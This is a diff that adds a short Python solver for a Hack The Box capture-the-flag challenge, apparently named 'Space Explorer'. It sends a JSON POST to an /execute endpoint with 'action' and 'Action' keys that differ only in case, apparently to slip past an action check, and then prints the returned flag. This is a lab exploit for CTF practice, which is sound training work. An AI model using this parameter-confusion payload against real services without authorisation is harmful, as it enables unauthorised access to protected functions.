@@ -1,0 +1,36 @@
+#!/usr/bin/env python3
+"""Retrieve the live Space Explorer flag and print it (no file writes).
+
+Usage: python3 autopawn.py.txt http://<HTB-instance-ip>:<port>
+Uses only the Python standard library.
+"""
+
+import json
+import re
+import sys
+import urllib.request
+
+
+def main():
+    if len(sys.argv) != 2:
+        raise SystemExit(f"Usage: {sys.argv[0]} http://<HTB-instance-ip>:<port>")
+
+    url = sys.argv[1].rstrip("/") + "/execute"
+    body = b'{"action":"getSecureCode","Action":"getcosmic"}'
+    request = urllib.request.Request(
+        url,
+        data=body,
+        headers={"Content-Type": "application/json"},
+        method="POST",
+    )
+    with urllib.request.urlopen(request, timeout=10) as response:
+        result = json.load(response)
+
+    flag = result.get("flag", "")
+    if not re.fullmatch(r"HTB\{[^}]+\}", flag):
+        raise SystemExit(f"Unexpected response: {result}")
+    print(flag)
+
+
+if __name__ == "__main__":
+    main()
